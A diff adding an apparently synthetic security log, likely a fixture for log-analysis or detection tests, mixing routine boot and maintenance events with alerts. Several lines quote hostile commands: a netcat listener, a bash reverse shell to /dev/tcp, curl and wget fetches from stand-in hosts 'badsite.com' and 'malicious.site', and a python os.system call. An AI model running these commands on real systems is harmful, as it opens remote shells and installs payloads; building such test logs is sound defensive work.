@@ -1,0 +1,38 @@
+[2025-08-01 00:00:01] INFO: System booting...
+[2025-08-01 00:00:05] INFO: Kernel modules loaded.
+[2025-08-01 00:00:10] INFO: Network interface eth0 initialized.
+[2025-08-01 00:00:15] INFO: Time sync with NTP server successful.
+[2025-08-01 00:00:20] INFO: Launching monitoring agent...
+[2025-08-01 00:00:25] INFO: Monitoring agent connected.
+[2025-08-01 00:01:00] WARNING: Multiple failed login attempts from 172.16.5.14.
+[2025-08-01 00:01:30] INFO: User 'admin' login successful.
+[2025-08-01 00:02:00] ALERT: Suspicious process started: /usr/bin/nc -lvp 4444
+[2025-08-01 00:02:15] ERROR: Connection from unknown IP 45.33.21.99.
+[2025-08-01 00:02:30] INFO: Audit service restarted.
+[2025-08-01 00:02:45] WARNING: User tried to escalate privileges via sudo.
+[2025-08-01 00:03:00] ERROR: Unauthorized access to /etc/shadow.
+[2025-08-01 00:03:15] INFO: New SSH key added for user 'deploy'.
+[2025-08-01 00:03:30] WARNING: User 'test' failed login 5 times.
+[2025-08-01 00:04:00] INFO: Backup completed.
+[2025-08-01 00:04:30] INFO: Log rotation triggered.
+[2025-08-01 00:05:00] WARNING: root access attempt detected from IP 192.168.10.22.
+[2025-08-01 00:05:30] ALERT: Potential reverse shell detected using bash -i >& /dev/tcp/192.168.0.1/8080 0>&1
+[2025-08-01 00:06:00] INFO: Kernel update applied.
+[2025-08-01 00:06:30] INFO: Scheduled cron job started.
+[2025-08-01 00:07:00] WARNING: SQL injection attempt in login form by user 'hacker'.
+[2025-08-01 00:07:30] INFO: User 'guest' login failed.
+[2025-08-01 00:08:00] ERROR: Unexpected script execution: python -c 'import os; os.system("whoami")'
+[2025-08-01 00:08:30] INFO: App server restarted.
+[2025-08-01 00:09:00] INFO: System health nominal.
+[2025-08-01 00:09:30] WARNING: Excessive outbound traffic detected to IP 8.8.8.8
+[2025-08-01 00:10:00] ALERT: Malicious activity detected in HTTP request /admin/deleteAll
+[2025-08-01 00:10:30] INFO: WAF rule updated.
+[2025-08-01 00:11:00] WARNING: curl http://badsite.com downloaded to /tmp/.
+[2025-08-01 00:11:30] INFO: CPU temperature stable.
+[2025-08-01 00:12:00] WARNING: Suspicious binary execution: /tmp/a.out
+[2025-08-01 00:12:30] INFO: Load average normalized.
+[2025-08-01 00:13:00] INFO: Cleanup process completed.
+[2025-08-01 00:13:30] ERROR: User tried to install wget http://malicious.site/payload
+[2025-08-01 00:14:00] INFO: Firewall reloaded.
+[2025-08-01 00:14:30] WARNING: Brute force login attempts from 10.10.34.22.
+[2025-08-01 00:15:00] INFO: Maintenance window ended.
